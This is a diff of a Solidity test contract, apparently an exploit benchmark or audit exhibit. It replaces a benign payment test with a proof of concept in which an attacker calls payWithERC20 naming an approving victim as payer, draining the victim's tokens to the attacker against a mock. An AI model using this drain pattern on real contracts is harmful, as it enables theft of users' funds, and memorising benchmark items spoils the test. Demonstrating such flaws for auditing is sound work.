@@ -5,42 +5,24 @@ import "./ExhibitHarness.sol";
 import "../MockERC20.sol";
 
 contract Exploit_256_L05_r1 is ExhibitHarness {
-    uint256 constant COST = 100;
-
-    function _setup() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
-    }
-
     function exploit() internal override {
+        address victim = address(0xBEEF);
+        address attacker = address(0xCAFE);
+        uint256 amount = 100e18;
+
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
         _impact("token_decimals", 18);
-        _setup();
 
-        address attacker = address(0xBEEF);
-        mockToken.mint(attacker, 1000);
+        vm.prank(attacker);
+        blueprint.payWithERC20(address(mockToken), amount, victim, attacker);
 
-        uint256 cost = blueprint.paymentOpCostMp(address(mockToken), "create_agent");
-        assertEq(cost, COST, "cost mapping mismatch");
-
-        // Underpayment: approve cost-1, call must revert
-        vm.startPrank(attacker);
-        mockToken.approve(address(blueprint), COST - 1);
-        vm.expectRevert();
-        blueprint.createAgentWithToken(
-            bytes32(uint256(1)), "proposal", address(0), "server", address(mockToken)
-        );
-        vm.stopPrank();
-
-        // Exact payment succeeds
-        vm.startPrank(attacker);
-        mockToken.approve(address(blueprint), COST);
-        blueprint.createAgentWithToken(
-            bytes32(uint256(2)), "proposal", address(0), "server", address(mockToken)
-        );
-        vm.stopPrank();
-
-        // Cost mapping unchanged, exact fee collected
-        assertEq(blueprint.paymentOpCostMp(address(mockToken), "create_agent"), COST, "cost altered");
-        assertEq(mockToken.balanceOf(address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578)), COST, "fee mismatch");
+        assertEq(mockToken.balanceOf(victim), 900e18, "victim not drained");
+        assertEq(mockToken.balanceOf(attacker), amount, "attacker not enriched");
     }
 }
